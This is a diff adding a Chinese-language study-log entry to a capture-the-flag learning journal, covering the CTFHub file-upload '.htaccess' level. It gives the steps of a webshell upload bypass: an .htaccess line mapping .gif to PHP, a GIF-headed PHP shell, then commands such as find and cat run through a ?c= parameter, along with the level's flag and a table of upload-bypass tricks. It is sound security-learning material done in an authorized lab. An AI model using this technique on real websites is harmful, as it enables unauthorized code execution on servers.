@@ -1533,3 +1533,116 @@ php  = 藏在里面的"货物"
 所有测试都在 CTFHub 授权靶场。图片马是常用的 webshell 上传手法，未经授权对真实网站使用是违法的。
 
 **下阶段目标**：文件上传剩下的关卡（`.htaccess`、00 截断、双写后缀）；或者开始 XSS。
+# 2026年12月7日 学习日志 (Day 38)
+
+**核心任务**：CTFHub「文件上传 · .htaccess」通关，学会用"改服务器规则"绕过后缀白名单；顺便把五关的对照关系理清了。
+
+### 📌 今日硬核知识点
+
+**1. `.htaccess` 不是"检查层"，是"改规则"**
+
+```
+前端验证  = 门卫在门口查你
+后端验证  = 门卫在屋里查你
+.htaccess = 你改了门卫的《放行规则手册》
+```
+
+前两个是"拦你"，`.htaccess` 是"改规则"。
+
+**2. 这关的限制是"后缀白名单"**
+
+```
+只允许：jpg / jpeg / png / gif
+不允许：php
+```
+
+矛盾：能传的（.gif）不执行，能执行的（.php）不能传。
+
+**3. 破局方法**
+
+```
+① 上传 .htaccess
+   内容：AddType application/x-httpd-php .gif
+   → 告诉 Apache："以后 .gif 归 PHP 管"
+
+② 上传 shell.gif（内容是 php）
+   → 后缀合法，能过白名单
+
+③ 访问 shell.gif → 按新规则执行 PHP
+```
+
+**相当于：你不让我传 php，那我让 gif 变成 php。**
+
+**4. 生效条件（不是万能）**
+
+| 条件 | 说明 |
+|---|---|
+| Apache | Nginx 不认 |
+| AllowOverride 开启 | 关了就无效 |
+| 上传目录可执行 | 有些配置禁止 |
+
+**越精巧的手法，条件越苛刻。**
+
+**5. 白名单 vs 黑名单**
+
+```
+黑名单：禁 .php → 换 .phtml 就过（容易）
+白名单：只许图片 → 图片马 / .htaccess / 解析漏洞（难）
+```
+
+### 🚀 实战项目演练
+
+**完整流程**
+
+```
+① 创建 .htaccess（AddType application/x-httpd-php .gif）
+② 创建 shell_ht.gif（GIF89a + php）
+③ 上传 .htaccess
+④ 上传 shell_ht.gif
+⑤ 访问 ?c=id → uid=33(www-data)... ✅
+⑥ ?c=find / -name "flag*" → /var/www/html/flag_1111112623.php
+⑦ ?c=cat /var/www/html/flag_1111112623.php → ctfhub{0b548b7e4d318cf8fd216298}
+```
+
+**flag：`ctfhub{0b548b7e4d318cf8fd216298}`**
+
+**五关对照表**
+
+| 关卡 | 查什么 | 绕法 |
+|---|---|---|
+| 无验证 | 不查 | 直接传 |
+| 前端验证 | 浏览器 JS 查后缀 | Burp 改 filename |
+| MIME 类型 | Content-Type | 改 Content-Type |
+| 文件头检测 | getimagesize | 图片马（真图片 + php） |
+| .htaccess | 后缀白名单 | 改 Apache 规则 |
+
+### 🐛 踩坑与 Debug 记录
+
+1. **`.htaccess` 是隐藏文件**：Windows 资源管理器看不到，要开"显示隐藏文件"
+2. **URL 空格丢失**：`?c=cat /path` 空格丢了变 `cat/path`，用 `%20` 或 Python
+3. **找不到 flag**：先 `ls -la /var/www/html/` 看目录，再 cat 具体文件
+
+### 💡 认知突破与安全底线
+
+**1. "改规则"比"绕检查"更高级**
+
+前面几关都是"骗检查"（改名字、改标签、装图片），这关是**直接改服务器的行为规则**。
+
+**思路层级：**
+```
+L1 改请求（前端验证）
+L2 改内容（图片马）
+L3 改规则（.htaccess）← 这关
+```
+
+**2. 每个手法的"适用边界"**
+
+`.htaccess` 看起来很万能，但有硬条件（Apache + AllowOverride）。
+
+**真实渗透里，先判断环境，再选手法——不能拿一个招到处套。**
+
+**3. 白帽子红线**
+
+所有测试都在 CTFHub 授权靶场。`.htaccess` 上传是常见的 getshell 手法，未经授权对真实网站使用是违法的。
+
+**下阶段目标**：文件上传剩两关（00 截断、双写后缀）；之后开始 XSS 或者回到文件上传的"解析漏洞"。
